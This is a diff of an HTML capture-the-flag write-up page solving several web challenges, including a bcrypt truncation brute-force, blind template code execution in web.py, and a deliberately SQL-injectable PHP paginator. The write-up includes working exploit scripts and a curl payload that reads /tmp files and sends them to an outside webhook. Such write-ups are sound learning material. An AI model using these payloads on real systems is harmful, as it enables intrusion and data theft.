class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br><span class="line">52</span><br><span class="line">53</span><br><span class="line">54</span><br><span class="line">55</span><br><span class="line">56</span><br><span class="line">57</span><br><span class="line">58</span><br><span class="line">59</span><br><span class="line">60</span><br><span class="line">61</span><br><span class="line">62</span><br><span class="line">63</span><br><span class="line">64</span><br><span class="line">65</span><br><span class="line">66</span><br><span class="line">67</span><br><span class="line">68</span><br><span class="line">69</span><br><span class="line">70</span><br><span class="line">71</span><br></pre></td><td class="code"><pre><span class="line">from flask import Flask, request, redirect, render_template_string</span><br><span class="line">import sys</span><br><span class="line">import os</span><br><span class="line">import bcrypt</span><br><span class="line">import urllib.parse</span><br><span class="line"></span><br><span class="line">app = Flask(__name__)</span><br><span class="line">app.secret_key = os.urandom(16);</span><br><span class="line"># This is super strong! The password was generated quite securely. Here are the first 70 bytes, since you won&#x27;t be able to brute-force the rest anyway...</span><br><span class="line"># &gt;&gt;&gt; strongpw = bcrypt.hashpw(os.urandom(128),bcrypt.gensalt())</span><br><span class="line"># &gt;&gt;&gt; strongpw[:71]</span><br><span class="line"># b&#x27;\xec\x9f\xe0a\x978\xfc\xb6:T\xe2\xa0\xc9&lt;\x9e\x1a\xa5\xfao\xb2\x15\x86\xe5$\x86Z\x1a\xd4\xca#\x15\xd2x\xa0\x0e0\xca\xbc\x89T\xc5V6\xf1\xa4\xa8S\x8a%I\xd8gI\x15\xe9\xe7$M\x15\xdc@\xa9\xa1@\x9c\xeee\xe0\xe0\xf76&#x27;</span><br><span class="line">app.ADMIN_PW_HASH = b&#x27;$2b$12$8bMrI6D9TMYXeMv8pq8RjemsZg.HekhkQUqLymBic/cRhiKRa3YPK&#x27;</span><br><span class="line">FLAG = open(&quot;flag.txt&quot;).read();</span><br><span class="line"></span><br><span class="line">@app.route(&#x27;/source&#x27;)</span><br><span class="line">def source():</span><br><span class="line">    return open(__file__).read()</span><br><span class="line"></span><br><span class="line">@app.route(&#x27;/&#x27;, methods=[&quot;GET&quot;])</span><br><span class="line">def index():</span><br><span class="line"></span><br><span class="line">    username = request.form.get(&quot;username&quot;, None)</span><br><span class="line">    password = request.form.get(&quot;password&quot;, None)</span><br><span class="line"></span><br><span class="line">    if username and password:</span><br><span class="line"></span><br><span class="line">        username = urllib.parse.unquote_to_bytes(username)</span><br><span class="line">        password = urllib.parse.unquote_to_bytes(password)</span><br><span class="line"></span><br><span class="line">        if username != b&quot;admin&quot;:</span><br><span class="line">            return &quot;Wrong user!&quot;</span><br><span class="line"></span><br><span class="line">        if len(password) &gt; 128:</span><br><span class="line">            return &quot;Password too long!&quot;</span><br><span class="line"></span><br><span class="line">        if not bcrypt.checkpw(password, app.ADMIN_PW_HASH):</span><br><span class="line">            return &quot;Wrong password!&quot;</span><br><span class="line"></span><br><span class="line">        return f&quot;&quot;&quot;Congrats! It appears you have successfully bf&#x27;ed the password. Here is your &#123;FLAG&#125;&quot;&quot;&quot;</span><br><span class="line"></span><br><span class="line">    # Use f-string formatting within the template string</span><br><span class="line">    template_string = &quot;&quot;&quot;</span><br><span class="line">    &lt;!DOCTYPE html&gt;</span><br><span class="line">    &lt;html lang=&quot;en&quot;&gt;</span><br><span class="line">    &lt;head&gt;</span><br><span class="line">        &lt;meta charset=&quot;UTF-8&quot;&gt;</span><br><span class="line">        &lt;meta http-equiv=&quot;X-UA-Compatible&quot; content=&quot;IE=edge&quot;&gt;</span><br><span class="line">        &lt;meta name=&quot;viewport&quot; content=&quot;width=device-width, initial-scale=1.0&quot;&gt;</span><br><span class="line">        &lt;title&gt;Bfail&lt;/title&gt;</span><br><span class="line">    &lt;/head&gt;</span><br><span class="line">    &lt;body&gt;</span><br><span class="line">        &lt;h1&gt;Login to get my secret, but &#x27;B&#x27;-ware of the strong password!&lt;/h1&gt;</span><br><span class="line">        &lt;form action=&quot;/&quot; method=&quot;post&quot;&gt;</span><br><span class="line">            &lt;label for=&quot;username&quot;&gt;Username:&lt;/label&gt;</span><br><span class="line">            &lt;input type=&quot;text&quot; name=&quot;username&quot;  placeholder=&quot;admin&quot;&gt;</span><br><span class="line">            &lt;br&gt;</span><br><span class="line">            &lt;label for=&quot;password&quot;&gt;Password:&lt;/label&gt;</span><br><span class="line">            &lt;input type=&quot;password&quot; name=&quot;password&quot;&gt;</span><br><span class="line">            &lt;br&gt;</span><br><span class="line">            &lt;button type=&quot;submit&quot;&gt;Login&lt;/button&gt;</span><br><span class="line">        &lt;/form&gt;</span><br><span class="line">    &lt;!-- See my &lt;a href=&quot;/source&quot;&gt;Source&lt;/a&gt; --&gt;</span><br><span class="line">    &lt;/body&gt;</span><br><span class="line">    &lt;/html&gt;</span><br><span class="line">    &quot;&quot;&quot;</span><br><span class="line"></span><br><span class="line">    return render_template_string(template_string)</span><br><span class="line"></span><br><span class="line">if __name__ == &#x27;__main__&#x27;:</span><br><span class="line">   app.run(debug=False, host=&quot;0.0.0.0&quot;, port=&quot;8080&quot;, threaded=True)</span><br></pre></td></tr></table></figure>
 <ul>
 <li>The code below contains the vulnerable code snippet.</li>
 </ul>
-<pre><code class="language-python3"># This is super strong! The password was generated quite securely. Here are the first 70 bytes, since you won't be able to brute-force the rest anyway...
-# &gt;&gt;&gt; strongpw = bcrypt.hashpw(os.urandom(128),bcrypt.gensalt())
-# &gt;&gt;&gt; strongpw[:71]
-# b'\xec\x9f\xe0a\x978\xfc\xb6:T\xe2\xa0\xc9&lt;\x9e\x1a\xa5\xfao\xb2\x15\x86\xe5$\x86Z\x1a\xd4\xca#\x15\xd2x\xa0\x0e0\xca\xbc\x89T\xc5V6\xf1\xa4\xa8S\x8a%I\xd8gI\x15\xe9\xe7$M\x15\xdc@\xa9\xa1@\x9c\xeee\xe0\xe0\xf76'
-app.ADMIN_PW_HASH = b'$2b$12$8bMrI6D9TMYXeMv8pq8RjemsZg.HekhkQUqLymBic/cRhiKRa3YPK'
-</code></pre>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line"># This is super strong! The password was generated quite securely. Here are the first 70 bytes, since you won&#x27;t be able to brute-force the rest anyway...</span><br><span class="line"># &gt;&gt;&gt; strongpw = bcrypt.hashpw(os.urandom(128),bcrypt.gensalt())</span><br><span class="line"># &gt;&gt;&gt; strongpw[:71]</span><br><span class="line"># b&#x27;\xec\x9f\xe0a\x978\xfc\xb6:T\xe2\xa0\xc9&lt;\x9e\x1a\xa5\xfao\xb2\x15\x86\xe5$\x86Z\x1a\xd4\xca#\x15\xd2x\xa0\x0e0\xca\xbc\x89T\xc5V6\xf1\xa4\xa8S\x8a%I\xd8gI\x15\xe9\xe7$M\x15\xdc@\xa9\xa1@\x9c\xeee\xe0\xe0\xf76&#x27;</span><br><span class="line">app.ADMIN_PW_HASH = b&#x27;$2b$12$8bMrI6D9TMYXeMv8pq8RjemsZg.HekhkQUqLymBic/cRhiKRa3YPK&#x27;</span><br></pre></td></tr></table></figure>
 <ul>
 <li>
 <p>The dev created a password with <code>os.urandom(128)</code> which will generate 128 bytes and a random salt which will be hashed with <code>bcrypt.hashpw()</code>.Also, the 71 bytes of the generated password was provided and also the admin_hash.I found a post on <a target="_blank" rel="noopener" href="https://security.stackexchange.com/questions/39849/does-bcrypt-have-a-maximum-password-length">Stack Overflow</a> which states that bcrypt's maximum length for a password is <code>72</code> bytes.If a password is <code>128</code> bytes long, bcrypt will only pick 72 bytes out it.In this case,we have only 71 bytes,we have to brute force the last bytes.I created a script to brute force by looping through a single byte produced with <code>os.urandom(1)</code>.We don't ned to bother about the salt because bcrypt deduces the salt when the hash is passed to the <code>checkpw()</code> function.</p>
@@ -362,387 +126,90 @@ app.ADMIN_PW_HASH = b'$2b$12$8bMrI6D9TMYXeMv8pq8RjemsZg.HekhkQUqLymBic/cRhiKRa3Y
 <p>Bruteforce script</p>
 </li>
 </ul>
-<pre><code class="language-python3">#! /usr/bin/env python3
-import bcrypt
-import os
-hash = b'$2b$12$8bMrI6D9TMYXeMv8pq8RjemsZg.HekhkQUqLymBic/cRhiKRa3YPK'
-password = b&quot;\xec\x9f\xe0a\x978\xfc\xb6:T\xe2\xa0\xc9&lt;\x9e\x1a\xa5\xfao\xb2\x15\x86\xe5$\x86Z\x1a\xd4\xca#\x15\xd2x\xa0\x0e0\xca\xbc\x89T\xc5V6\xf1\xa4\xa8S\x8a%I\xd8gI\x15\xe9\xe7$M\x15\xdc@\xa9\xa1@\x9c\xeee\xe0\xe0\xf76&quot;
-passed = b&quot;&quot;
-while True:
-    passed = password + os.urandom(1)
-    print(f&quot;[+] Checking {passed}&quot;)
-    if bcrypt.checkpw(passed,hash):
-        print(f&quot;[+] Password is {passed}&quot;)
-        exit()
-    else:
-        print(&quot;[+] incorrect&quot;)
-    passed = b''
-</code></pre>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br></pre></td><td class="code"><pre><span class="line">#! /usr/bin/env python3</span><br><span class="line">import bcrypt</span><br><span class="line">import os</span><br><span class="line">hash = b&#x27;$2b$12$8bMrI6D9TMYXeMv8pq8RjemsZg.HekhkQUqLymBic/cRhiKRa3YPK&#x27;</span><br><span class="line">password = b&quot;\xec\x9f\xe0a\x978\xfc\xb6:T\xe2\xa0\xc9&lt;\x9e\x1a\xa5\xfao\xb2\x15\x86\xe5$\x86Z\x1a\xd4\xca#\x15\xd2x\xa0\x0e0\xca\xbc\x89T\xc5V6\xf1\xa4\xa8S\x8a%I\xd8gI\x15\xe9\xe7$M\x15\xdc@\xa9\xa1@\x9c\xeee\xe0\xe0\xf76&quot;</span><br><span class="line">passed = b&quot;&quot;</span><br><span class="line">while True:</span><br><span class="line">    passed = password + os.urandom(1)</span><br><span class="line">    print(f&quot;[+] Checking &#123;passed&#125;&quot;)</span><br><span class="line">    if bcrypt.checkpw(passed,hash):</span><br><span class="line">        print(f&quot;[+] Password is &#123;passed&#125;&quot;)</span><br><span class="line">        exit()</span><br><span class="line">    else:</span><br><span class="line">        print(&quot;[+] incorrect&quot;)</span><br><span class="line">    passed = b&#x27;&#x27;</span><br></pre></td></tr></table></figure>
 <ul>
 <li>Result</li>
 </ul>
-<p><img src="https://github.com/user-attachments/assets/60fe45ac-7201-42f9-99be-97684f4297d0" alt="image"></p>
+<p class='item-img' data-src='https://github.com/user-attachments/assets/60fe45ac-7201-42f9-99be-97684f4297d0'><img src="https://github.com/user-attachments/assets/60fe45ac-7201-42f9-99be-97684f4297d0" alt="image"></p>
 <ul>
 <li>Then, I created a python script to pass the bytes password and get the flag.</li>
 </ul>
-<pre><code class="language-python3">#! /usr/bin/env python3
-import requests
-password = b'\xec\x9f\xe0a\x978\xfc\xb6:T\xe2\xa0\xc9&lt;\x9e\x1a\xa5\xfao\xb2\x15\x86\xe5$\x86Z\x1a\xd4\xca#\x15\xd2x\xa0\x0e0\xca\xbc\x89T\xc5V6\xf1\xa4\xa8S\x8a%I\xd8gI\x15\xe9\xe7$M\x15\xdc@\xa9\xa1@\x9c\xeee\xe0\xe0\xf76\xaa'
-
-data = {&quot;username&quot;:&quot;admin&quot;,&quot;password&quot;:password}
-url = &quot;http://52.59.124.14:5013/&quot;
-flag= requests.get(url,data=data).text
-print(flag)
-</code></pre>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br></pre></td><td class="code"><pre><span class="line">#! /usr/bin/env python3</span><br><span class="line">import requests</span><br><span class="line">password = b&#x27;\xec\x9f\xe0a\x978\xfc\xb6:T\xe2\xa0\xc9&lt;\x9e\x1a\xa5\xfao\xb2\x15\x86\xe5$\x86Z\x1a\xd4\xca#\x15\xd2x\xa0\x0e0\xca\xbc\x89T\xc5V6\xf1\xa4\xa8S\x8a%I\xd8gI\x15\xe9\xe7$M\x15\xdc@\xa9\xa1@\x9c\xeee\xe0\xe0\xf76\xaa&#x27;</span><br><span class="line"></span><br><span class="line">data = &#123;&quot;username&quot;:&quot;admin&quot;,&quot;password&quot;:password&#125;</span><br><span class="line">url = &quot;http://52.59.124.14:5013/&quot;</span><br><span class="line">flag= requests.get(url,data=data).text</span><br><span class="line">print(flag)</span><br></pre></td></tr></table></figure>
 <ul>
 <li>Flag-:<code>ENO{BCRYPT_FAILS_TO_B_COOL_IF_THE_PW_IS_TOO_LONG}</code></li>
 </ul>
-<p><img src="https://github.com/user-attachments/assets/4c81b59d-6366-4128-94f4-915cc241c980" alt="image"></p>
+<p class='item-img' data-src='https://github.com/user-attachments/assets/4c81b59d-6366-4128-94f4-915cc241c980'><img src="https://github.com/user-attachments/assets/4c81b59d-6366-4128-94f4-915cc241c980" alt="image"></p>
 <hr>
-<h3 id="temptation">TEMPTATION</h3>
+<h3 id="temptation"><a href="#temptation" class="headerlink" title="temptation"></a>TEMPTATION</h3>
 <hr>
-<p><img src="https://github.com/user-attachments/assets/fa642616-c4b2-4e90-ab05-662737537c77" alt="image"></p>
+<p class='item-img' data-src='https://github.com/user-attachments/assets/fa642616-c4b2-4e90-ab05-662737537c77'><img src="https://github.com/user-attachments/assets/fa642616-c4b2-4e90-ab05-662737537c77" alt="image"></p>
 <hr>
 <ul>
 <li>I was unable to get the source code using the path <code>/?source</code> but it worked when I pass a value to the query.</li>
 </ul>
-<p><img src="https://github.com/user-attachments/assets/642d24f6-5a6a-463b-ad95-a6aa159712a6" alt="image"></p>
+<p class='item-img' data-src='https://github.com/user-attachments/assets/642d24f6-5a6a-463b-ad95-a6aa159712a6'><img src="https://github.com/user-attachments/assets/642d24f6-5a6a-463b-ad95-a6aa159712a6" alt="image"></p>
 <ul>
 <li>Source Code-:</li>
 </ul>
-<pre><code class="language-python3">import web
-from web import form
-web.config.debug = False
-urls = (
-  '/', 'index'
-)
-app = web.application(urls, locals())
-render = web.template.render('templates/')
-FLAG = open(&quot;/tmp/flag.txt&quot;).read()
-
-temptation_Form = form.Form(
-    form.Password(&quot;temptation&quot;, description=&quot;What is your temptation?&quot;),
-    form.Button(&quot;submit&quot;, type=&quot;submit&quot;, description=&quot;Submit&quot;)
-)
-
-class index:
-    def GET(self):
-        try:
-            i = web.input()
-            if i.source:
-                return open(__file__).read()
-        except Exception as e:
-            pass
-        f = temptation_Form()
-        return render.index(f)
-
-    def POST(self):
-        f = temptation_Form()
-        if not f.validates():
-            return render.index(f)
-        i = web.input()
-        temptation = i.temptation
-        if 'flag' in temptation.lower():
-            return &quot;Too tempted!&quot;
-        try:
-            temptation = web.template.Template(f&quot;Your temptation is: {temptation}&quot;)()
-        except Exception as  e:
-            return &quot;Too tempted!&quot;
-        if str(temptation) == &quot;FLAG&quot;:
-            return FLAG
-        else:
-            return &quot;Too tempted!&quot;
-application = app.wsgifunc()
-if __name__ == &quot;__main__&quot;:
-    app.run()
-</code></pre>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br></pre></td><td class="code"><pre><span class="line">import web</span><br><span class="line">from web import form</span><br><span class="line">web.config.debug = False</span><br><span class="line">urls = (</span><br><span class="line">  &#x27;/&#x27;, &#x27;index&#x27;</span><br><span class="line">)</span><br><span class="line">app = web.application(urls, locals())</span><br><span class="line">render = web.template.render(&#x27;templates/&#x27;)</span><br><span class="line">FLAG = open(&quot;/tmp/flag.txt&quot;).read()</span><br><span class="line"></span><br><span class="line">temptation_Form = form.Form(</span><br><span class="line">    form.Password(&quot;temptation&quot;, description=&quot;What is your temptation?&quot;),</span><br><span class="line">    form.Button(&quot;submit&quot;, type=&quot;submit&quot;, description=&quot;Submit&quot;)</span><br><span class="line">)</span><br><span class="line"></span><br><span class="line">class index:</span><br><span class="line">    def GET(self):</span><br><span class="line">        try:</span><br><span class="line">            i = web.input()</span><br><span class="line">            if i.source:</span><br><span class="line">                return open(__file__).read()</span><br><span class="line">        except Exception as e:</span><br><span class="line">            pass</span><br><span class="line">        f = temptation_Form()</span><br><span class="line">        return render.index(f)</span><br><span class="line"></span><br><span class="line">    def POST(self):</span><br><span class="line">        f = temptation_Form()</span><br><span class="line">        if not f.validates():</span><br><span class="line">            return render.index(f)</span><br><span class="line">        i = web.input()</span><br><span class="line">        temptation = i.temptation</span><br><span class="line">        if &#x27;flag&#x27; in temptation.lower():</span><br><span class="line">            return &quot;Too tempted!&quot;</span><br><span class="line">        try:</span><br><span class="line">            temptation = web.template.Template(f&quot;Your temptation is: &#123;temptation&#125;&quot;)()</span><br><span class="line">        except Exception as  e:</span><br><span class="line">            return &quot;Too tempted!&quot;</span><br><span class="line">        if str(temptation) == &quot;FLAG&quot;:</span><br><span class="line">            return FLAG</span><br><span class="line">        else:</span><br><span class="line">            return &quot;Too tempted!&quot;</span><br><span class="line">application = app.wsgifunc()</span><br><span class="line">if __name__ == &quot;__main__&quot;:</span><br><span class="line">    app.run()</span><br></pre></td></tr></table></figure>
 <ul>
 <li>I have not solved web chalenges related to this <code>web.py</code> framework.I was able to get the main sink by reading the docs for  function <code>web.template.Template()</code> function.According to this <a target="_blank" rel="noopener" href="https://webpy.org/docs/0.3/templetor">page</a>, this function evaluates basically any python code passed to it.In relation to this challenge,it will amount to <code>Blind Remote Code Execution</code> because we will only be getting the results <code>Too Tempted</code>.</li>
 </ul>
-<pre><code class="language-python3"> try:
-            temptation = web.template.Template(f&quot;Your temptation is: {temptation}&quot;)()
-        except Exception as  e:
-            return &quot;Too tempted!&quot;
-        if str(temptation) == &quot;FLAG&quot;:
-            return FLAG
-        else:
-            return &quot;Too tempted!&quot;
-</code></pre>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br></pre></td><td class="code"><pre><span class="line">try:</span><br><span class="line">           temptation = web.template.Template(f&quot;Your temptation is: &#123;temptation&#125;&quot;)()</span><br><span class="line">       except Exception as  e:</span><br><span class="line">           return &quot;Too tempted!&quot;</span><br><span class="line">       if str(temptation) == &quot;FLAG&quot;:</span><br><span class="line">           return FLAG</span><br><span class="line">       else:</span><br><span class="line">           return &quot;Too tempted!&quot;</span><br></pre></td></tr></table></figure>
 <ul>
 <li>Documentation explantaion-:</li>
 </ul>
-<p><img src="https://github.com/user-attachments/assets/1677bed0-d6d7-4b70-83a5-4a59ab5a7e07" alt="image"></p>
+<p class='item-img' data-src='https://github.com/user-attachments/assets/1677bed0-d6d7-4b70-83a5-4a59ab5a7e07'><img src="https://github.com/user-attachments/assets/1677bed0-d6d7-4b70-83a5-4a59ab5a7e07" alt="image"></p>
 <hr>
-<h3 id="cooking-up-the-payload">Cooking up the payload</h3>
+<h3 id="cooking-up-the-payload"><a href="#cooking-up-the-payload" class="headerlink" title="cooking-up-the-payload"></a>Cooking up the payload</h3>
 <hr>
 <ul>
 <li>I created a payload with <code>__import__</code> to call module <code>os</code> for code execution.Since, it is blind, I leveraged on a <a target="_blank" rel="noopener" href="https://www.postb.in/">webhook</a> to receive requests.Lastly, I used curl to transfer the required information  that I need.</li>
 </ul>
 <p>Payload-:</p>
-<pre><code class="language-powershell">
- curl http://52.59.124.14:5011 -d &quot;temptation=`$`__import__('os').system('cat /tmp/* | curl https://www.postb.in/1738504441196-5407698529306 -d \'@-\'')&quot;
-
-</code></pre>
+<figure class="highlight powershell"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line"></span><br><span class="line"><span class="built_in">curl</span> http://<span class="number">52.59</span>.<span class="number">124.14</span>:<span class="number">5011</span> <span class="literal">-d</span> <span class="string">&quot;temptation=`$`__import__(&#x27;os&#x27;).system(&#x27;cat /tmp/* | curl https://www.postb.in/1738504441196-5407698529306 -d \&#x27;@-\&#x27;&#x27;)&quot;</span></span><br><span class="line"></span><br></pre></td></tr></table></figure>
 <ul>
 <li>Flag-: <code>ENO{T3M_Pl4T_3S_4r3_S3cUre!!}</code></li>
 </ul>
-<p><img src="https://github.com/user-attachments/assets/7f428860-30c4-4e1d-8e94-efd03decb5ab" alt="image"></p>
+<p class='item-img' data-src='https://github.com/user-attachments/assets/7f428860-30c4-4e1d-8e94-efd03decb5ab'><img src="https://github.com/user-attachments/assets/7f428860-30c4-4e1d-8e94-efd03decb5ab" alt="image"></p>
 <hr>
-<h3 id="paginator">Paginator</h3>
+<h3 id="paginator"><a href="#paginator" class="headerlink" title="paginator"></a>Paginator</h3>
 <hr>
-<p><img src="https://github.com/user-attachments/assets/2b69c99b-cb17-4168-8906-55ba36800727" alt="image"></p>
+<p class='item-img' data-src='https://github.com/user-attachments/assets/2b69c99b-cb17-4168-8906-55ba36800727'><img src="https://github.com/user-attachments/assets/2b69c99b-cb17-4168-8906-55ba36800727" alt="image"></p>
 <hr>
 <ul>
 <li>Source Code-:</li>
 </ul>
-<pre><code class="language-php">&lt;?php
-ini_set(&quot;error_reporting&quot;, 0);
-ini_set(&quot;display_errors&quot;,0);
-
-if(isset($_GET['source'])) {
-    highlight_file(__FILE__);
-}
-
-include &quot;flag.php&quot;;
-
-$db = new SQLite3('/tmp/db.db');
-try {
-  $db-&gt;exec(&quot;CREATE TABLE pages (id INTEGER PRIMARY KEY, title TEXT UNIQUE, content TEXT)&quot;);
-  $db-&gt;exec(&quot;INSERT INTO pages (title, content) VALUES ('Flag', '&quot; . base64_encode($FLAG) . &quot;')&quot;);
-  $db-&gt;exec(&quot;INSERT INTO pages (title, content) VALUES ('Page 1', 'This is not a flag, but just a boring page.')&quot;);
-  $db-&gt;exec(&quot;INSERT INTO pages (title, content) VALUES ('Page 2', 'This is not a flag, but just a boring page.')&quot;);
-  $db-&gt;exec(&quot;INSERT INTO pages (title, content) VALUES ('Page 3', 'This is not a flag, but just a boring page.')&quot;);
-  $db-&gt;exec(&quot;INSERT INTO pages (title, content) VALUES ('Page 4', 'This is not a flag, but just a boring page.')&quot;);
-  $db-&gt;exec(&quot;INSERT INTO pages (title, content) VALUES ('Page 5', 'This is not a flag, but just a boring page.')&quot;);
-  $db-&gt;exec(&quot;INSERT INTO pages (title, content) VALUES ('Page 6', 'This is not a flag, but just a boring page.')&quot;);
-  $db-&gt;exec(&quot;INSERT INTO pages (title, content) VALUES ('Page 7', 'This is not a flag, but just a boring page.')&quot;);
-  $db-&gt;exec(&quot;INSERT INTO pages (title, content) VALUES ('Page 8', 'This is not a flag, but just a boring page.')&quot;);
-  $db-&gt;exec(&quot;INSERT INTO pages (title, content) VALUES ('Page 9', 'This is not a flag, but just a boring page.')&quot;);
-  $db-&gt;exec(&quot;INSERT INTO pages (title, content) VALUES ('Page 10', 'This is not a flag, but just a boring page.')&quot;);
-} catch(Exception $e) {
-  //var_dump($e);
-}
-
-
-if(isset($_GET['p']) &amp;&amp; str_contains($_GET['p'], &quot;,&quot;)) {
-  [$min, $max] = explode(&quot;,&quot;,$_GET['p']);
-  if(intval($min) &lt;= 1 ) {
-    die(&quot;This post is not accessible...&quot;);
-  }
-  try {
-    $q = &quot;SELECT * FROM pages WHERE id &gt;= $min AND id &lt;= $max&quot;;
-    $result = $db-&gt;query($q);
-    while ($row = $result-&gt;fetchArray(SQLITE3_ASSOC)) {
-      echo $row['title'] . &quot; (ID=&quot;. $row['id'] . &quot;) has content: \&quot;&quot; . $row['content'] . &quot;\&quot;&lt;br&gt;&quot;;
-    }
-  }catch(Exception $e) {
-    echo &quot;Try harder!&quot;;
-  }
-} else {
-    echo &quot;Try harder!&quot;;
-}
-?&gt;
-
-</code></pre>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br></pre></td><td class="code"><pre><span class="line"><span class="meta">&lt;?php</span></span><br><span class="line"><span class="title function_ invoke__">ini_set</span>(<span class="string">&quot;error_reporting&quot;</span>, <span class="number">0</span>);</span><br><span class="line"><span class="title function_ invoke__">ini_set</span>(<span class="string">&quot;display_errors&quot;</span>,<span class="number">0</span>);</span><br><span class="line"></span><br><span class="line"><span class="keyword">if</span>(<span class="keyword">isset</span>(<span class="variable">$_GET</span>[<span class="string">&#x27;source&#x27;</span>])) &#123;</span><br><span class="line">    <span class="title function_ invoke__">highlight_file</span>(<span class="keyword">__FILE__</span>);</span><br><span class="line">&#125;</span><br><span class="line"></span><br><span class="line"><span class="keyword">include</span> <span class="string">&quot;flag.php&quot;</span>;</span><br><span class="line"></span><br><span class="line"><span class="variable">$db</span> = <span class="keyword">new</span> <span class="title class_">SQLite3</span>(<span class="string">&#x27;/tmp/db.db&#x27;</span>);</span><br><span class="line"><span class="keyword">try</span> &#123;</span><br><span class="line">  <span class="variable">$db</span>-&gt;<span class="title function_ invoke__">exec</span>(<span class="string">&quot;CREATE TABLE pages (id INTEGER PRIMARY KEY, title TEXT UNIQUE, content TEXT)&quot;</span>);</span><br><span class="line">  <span class="variable">$db</span>-&gt;<span class="title function_ invoke__">exec</span>(<span class="string">&quot;INSERT INTO pages (title, content) VALUES (&#x27;Flag&#x27;, &#x27;&quot;</span> . <span class="title function_ invoke__">base64_encode</span>(<span class="variable">$FLAG</span>) . <span class="string">&quot;&#x27;)&quot;</span>);</span><br><span class="line">  <span class="variable">$db</span>-&gt;<span class="title function_ invoke__">exec</span>(<span class="string">&quot;INSERT INTO pages (title, content) VALUES (&#x27;Page 1&#x27;, &#x27;This is not a flag, but just a boring page.&#x27;)&quot;</span>);</span><br><span class="line">  <span class="variable">$db</span>-&gt;<span class="title function_ invoke__">exec</span>(<span class="string">&quot;INSERT INTO pages (title, content) VALUES (&#x27;Page 2&#x27;, &#x27;This is not a flag, but just a boring page.&#x27;)&quot;</span>);</span><br><span class="line">  <span class="variable">$db</span>-&gt;<span class="title function_ invoke__">exec</span>(<span class="string">&quot;INSERT INTO pages (title, content) VALUES (&#x27;Page 3&#x27;, &#x27;This is not a flag, but just a boring page.&#x27;)&quot;</span>);</span><br><span class="line">  <span class="variable">$db</span>-&gt;<span class="title function_ invoke__">exec</span>(<span class="string">&quot;INSERT INTO pages (title, content) VALUES (&#x27;Page 4&#x27;, &#x27;This is not a flag, but just a boring page.&#x27;)&quot;</span>);</span><br><span class="line">  <span class="variable">$db</span>-&gt;<span class="title function_ invoke__">exec</span>(<span class="string">&quot;INSERT INTO pages (title, content) VALUES (&#x27;Page 5&#x27;, &#x27;This is not a flag, but just a boring page.&#x27;)&quot;</span>);</span><br><span class="line">  <span class="variable">$db</span>-&gt;<span class="title function_ invoke__">exec</span>(<span class="string">&quot;INSERT INTO pages (title, content) VALUES (&#x27;Page 6&#x27;, &#x27;This is not a flag, but just a boring page.&#x27;)&quot;</span>);</span><br><span class="line">  <span class="variable">$db</span>-&gt;<span class="title function_ invoke__">exec</span>(<span class="string">&quot;INSERT INTO pages (title, content) VALUES (&#x27;Page 7&#x27;, &#x27;This is not a flag, but just a boring page.&#x27;)&quot;</span>);</span><br><span class="line">  <span class="variable">$db</span>-&gt;<span class="title function_ invoke__">exec</span>(<span class="string">&quot;INSERT INTO pages (title, content) VALUES (&#x27;Page 8&#x27;, &#x27;This is not a flag, but just a boring page.&#x27;)&quot;</span>);</span><br><span class="line">  <span class="variable">$db</span>-&gt;<span class="title function_ invoke__">exec</span>(<span class="string">&quot;INSERT INTO 